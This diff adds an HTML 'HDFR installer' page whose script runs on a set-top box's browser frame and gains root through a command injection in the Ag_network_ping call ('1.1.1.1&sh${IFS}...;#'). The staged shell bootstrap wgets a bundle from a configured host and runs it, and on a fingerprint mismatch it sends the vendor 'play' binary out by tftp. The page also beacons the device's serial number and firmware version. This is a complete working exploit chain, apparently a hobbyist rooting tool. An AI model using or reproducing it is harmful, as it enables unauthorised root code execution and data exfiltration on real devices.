@@ -1,0 +1,200 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>HDFR installer</title>
+<script>
+/* Runs inside the SUI frame. Stages a bootstrap, fires it through the ping
+   injection, then polls the progress file the scripts append to.
+   No pipes in the staged text: Ag_textFile re-parses as fd|data|len. */
+(function () {
+  var BOOT = "/root/hdfi_boot.txt";
+  var PROG = "/root/hdfi_progress.txt";
+  var CHUNK = 300;
+  var NL = String.fromCharCode(10);
+  /* Identifies THIS run in an append-only progress file, so a previous run's
+     failure cannot be mistaken for this one's. */
+  var TOKEN = String(new Date().getTime()) + "-" + Math.floor(Math.random() * 1000000);
+
+  function beacon(q) { new Image().src = "/__inst?" + q; }
+  function b(k, v) { beacon(k + "=" + encodeURIComponent(String(v).slice(0, 260))); }
+
+  var p;
+  try { p = new AVPlayer(); } catch (e) { b("ctor_err", e.message); return; }
+  try { b("ver", p.Ag_system_getSoftwareVersion()); b("serial", p.Ag_system_getSerialNum()); } catch (e) { }
+
+  function getJSON(url, ok, fail) {
+    var x = new XMLHttpRequest();
+    x.open("GET", url + "?t=" + (new Date().getTime()), true);
+    x.timeout = 5000;
+    x.onload = function () {
+      if (x.status !== 200) { fail("http " + x.status); return; }
+      try { ok(JSON.parse(x.responseText)); } catch (e) { fail("json: " + e.message); }
+    };
+    x.onerror = function () { fail("network"); };
+    x.ontimeout = function () { fail("timeout"); };
+    x.send();
+  }
+
+  function writeText(path, text, done) {
+    var fd;
+    /* open() is O_APPEND: without removing first, a re-run concatenates and the
+       shell executes the PREVIOUS script (which carries a stale md5). */
+    try { p.Ag_textFile_remove(path); } catch (e) { }
+    try { fd = p.Ag_textFile_open(path); } catch (e) { done("open: " + e.message); return; }
+    var off = 0, guard = 0;
+    while (off < text.length && guard++ < 200) {
+      var want = Math.min(CHUNK, text.length - off);
+      var n;
+      try { n = p.Ag_textFile_write(fd, text.substr(off, want), want); }
+      catch (e) { try { p.Ag_textFile_close(fd); } catch (e2) { } done("write: " + e.message); return; }
+      if (!n || n < 0) { try { p.Ag_textFile_close(fd); } catch (e3) { } done("write stopped at " + off); return; }
+      off += n;
+    }
+    try { p.Ag_textFile_close(fd); } catch (e) { }
+    var size;
+    try { size = p.Ag_textFile_getFileSize(path); } catch (e) { size = -1; }
+    /* Size is megabytes as a float; anything but the exact length means the
+       write appended to something that was already there. */
+    var bytes = Math.round(size * 1048576);
+    if (size < 0 || Math.abs(bytes - text.length) > 2) {
+      done("size mismatch: wrote " + off + "b, file is " + bytes + "b, expected " + text.length + "b");
+      return;
+    }
+    done(null, off, size);
+  }
+
+  /* THE BOOTSTRAP. No pipes, no timestamped names, no dependence on the clock.
+     install and uninstall share this payload; /__config says which. */
+  function bootstrap(cfg) {
+    var script = (cfg.mode === "uninstall") ? "uninstall.sh" : "install.sh";
+    var logf = (cfg.mode === "uninstall") ? "/root/hdfi_uninstall.log" : "/root/hdfi_install.log";
+    return [
+      "#!/bin/sh",
+      "H=" + cfg.host,
+      "M=" + cfg.md5,
+      "W=/tmp/hdfi_$$",
+      "F0=" + (cfg.fp && cfg.fp.play ? cfg.fp.play : ""),
+      "F1=" + (cfg.fp && cfg.fp.libnexus ? cfg.fp.libnexus : ""),
+      "F2=" + (cfg.fp && cfg.fp.libzebra ? cfg.fp.libzebra : ""),
+      "FPP=" + (cfg.fp_paths ? cfg.fp_paths.play : "/usr/local/bin/nxserver/play"),
+      "FPN=" + (cfg.fp_paths ? cfg.fp_paths.libnexus : "/usr/local/lib/libnexus.so"),
+      "FPZ=" + (cfg.fp_paths ? cfg.fp_paths.libzebra : "/home/hybroad/lib/libzebra.so"),
+      "TP=" + (cfg.tftp_port || 6969),
+      "D=" + (cfg.restore_dns || ""),
+      "P=" + PROG,
+      "echo stage=boot run=" + TOKEN + " pid=$$ >> $P",
+      "mkdir -p $W",
+      "cd $W",
+      "if [ $? -ne 0 ]; then echo stage=cd_failed >> $P; exit 1; fi",
+      "echo stage=workdir_$W >> $P",
+      "wget -q -O bundle.tgz http://$H/__bundle",
+      "R=$?",
+      "if [ $R -ne 0 ]; then echo stage=wget_failed_rc_$R >> $P; exit 1; fi",
+      "B=$(wc -c < bundle.tgz)",
+      "echo stage=downloaded_$B >> $P",
+      "S=$(md5sum bundle.tgz)",
+      "S=${S%% *}",
+      "if [ \"$S\" != \"$M\" ]; then echo stage=md5_failed_have_${S}_want_${M} >> $P; exit 1; fi",
+      "echo stage=md5_ok >> $P",
+      "tar xzf bundle.tgz",
+      "if [ $? -ne 0 ]; then echo stage=untar_failed >> $P; exit 1; fi",
+      "echo stage=untarred >> $P",
+      /* Version gate: hdfrd's struct layouts come from the DWARF in play, so a
+         box whose vendor files differ is not safe to install onto. Hash first;
+         on a mismatch push play to the installer, record it, then refuse. */
+      "A=$(md5sum $FPP)", "A=${A%% *}",
+      "B=$(md5sum $FPN)", "B=${B%% *}",
+      "C=$(md5sum $FPZ)", "C=${C%% *}",
+      "echo stage=fp_have_${A}_${B}_${C} >> $P",
+      "X=${A}:${B}:${C}",
+      "Y=${F0}:${F1}:${F2}",
+      "if [ \"$X\" != \"$Y\" ]; then",
+      "  echo stage=fingerprint_mismatch >> $P",
+      "  cp $FPP /tmp/play.bin 2>/dev/null",
+      "  tftp -p -l /tmp/play.bin -r play.bin $H $TP >> $P 2>&1",
+      "  echo stage=fp_collect_rc_$? >> $P",
+      "  if [ \"$HDFR_FORCE\" = \"1\" ]; then echo stage=fp_forced >> $P; else echo stage=fp_refused >> $P; exit 9; fi",
+      "fi",
+      "echo stage=fp_ok >> $P",
+      "HDFI_PROGRESS=$P HDFI_RESTORE_DNS=$H HDFI_RESTORE_DNS_TO=$D sh ./" + script + " . >> " + logf + " 2>&1",
+      "echo stage=install_rc_$? >> $P"
+    ].join(NL) + NL;
+  }
+
+  getJSON("/__config", function (cfg) {
+    b("config", cfg.host + " " + cfg.size + "B " + cfg.md5.slice(0, 8));
+    b("mode", cfg.mode);
+    var text = bootstrap(cfg);
+    if (text.indexOf("|") >= 0) { b("FATAL_pipe", text.substr(text.indexOf("|") - 20, 60)); return; }
+    writeText(BOOT, text, function (err, wrote, size) {
+      if (err) { b("stage_err", err); return; }
+      b("staged", wrote + "b size=" + size);
+      /* ping runs in a background thread: it returns before the script does */
+      var ret;
+      try { ret = p.Ag_network_ping("1.1.1.1&sh${IFS}" + BOOT + ";#", 0); }
+      catch (e) { b("ping_err", e.message); return; }
+      b("ping_ret", ret);
+      poll(0);
+    });
+  }, function (why) { b("config_err", why); });
+
+  var last = "";
+  var queue = [], pumping = false, finishFlag = "";
+  /* One stage per request. The box cuts a long URL off mid-token - at about
+     260 bytes it dropped "payload_verified" to "payload_ve" and everything
+     after it - so keep every piece far below that. The longest token we send
+     is an fp_have line, ~114 bytes encoded. */
+  function enqueue(text) {
+    var parts = text.split("|");
+    for (var i = 0; i < parts.length; i++) {
+      var t = parts[i];
+      if (!t) continue;
+      while (t.length > 200) { queue.push(t.slice(0, 200)); t = t.slice(200); }
+      queue.push(t);
+    }
+    if (!pumping) pump();
+  }
+  function pump() {
+    if (!queue.length) {
+      pumping = false;
+      if (finishFlag) { var f = finishFlag; finishFlag = ""; b("finished", f); }
+      return;
+    }
+    pumping = true;
+    b("progress", queue.shift());
+    setTimeout(pump, 120);
+  }
+  function finishWhenDrained(flag) {
+    finishFlag = flag;
+    if (!pumping && !queue.length) { finishFlag = ""; b("finished", flag); }
+  }
+  function poll(n) {
+    if (n > 90) { b("poll_timeout", last.replace(/\n/g, "|")); return; }
+    var fd, chunk, out = "", guard = 0;
+    try { fd = p.Ag_textFile_open(PROG); } catch (e) { setTimeout(function () { poll(n + 1); }, 2000); return; }
+    try {
+      while (guard++ < 16) {
+        chunk = String(p.Ag_textFile_read(fd, 512));
+        if (chunk === "0" || chunk === "" || chunk === "undefined") break;
+        out += chunk;
+      }
+    } catch (e) { }
+    try { p.Ag_textFile_close(fd); } catch (e) { }
+    /* Show, and judge, only this run's lines. */
+    var mark = out.lastIndexOf("stage=boot run=" + TOKEN);
+    if (mark < 0) { setTimeout(function () { poll(n + 1); }, 2000); return; }
+    var view = out.substr(mark);
+    if (view.length > last.length) {
+      /* One poll can carry several stages. Sending them as a single query
+         string overruns the request-line limit and the tail is silently cut -
+         which looked like the install stopping after payload_verified. Send
+         bounded pieces instead, and only report finished once they are out. */
+      enqueue(view.substr(last.length).replace(/\n/g, "|"));
+      last = view;
+    }
+    var flag = view.indexOf("stage=done") >= 0 ? "done"
+             : view.indexOf("stage=failed") >= 0 ? "failed" : "";
+    if (flag) { finishWhenDrained(flag); return; }
+    setTimeout(function () { poll(n + 1); }, 2000);
+  }
+})();
+</script>
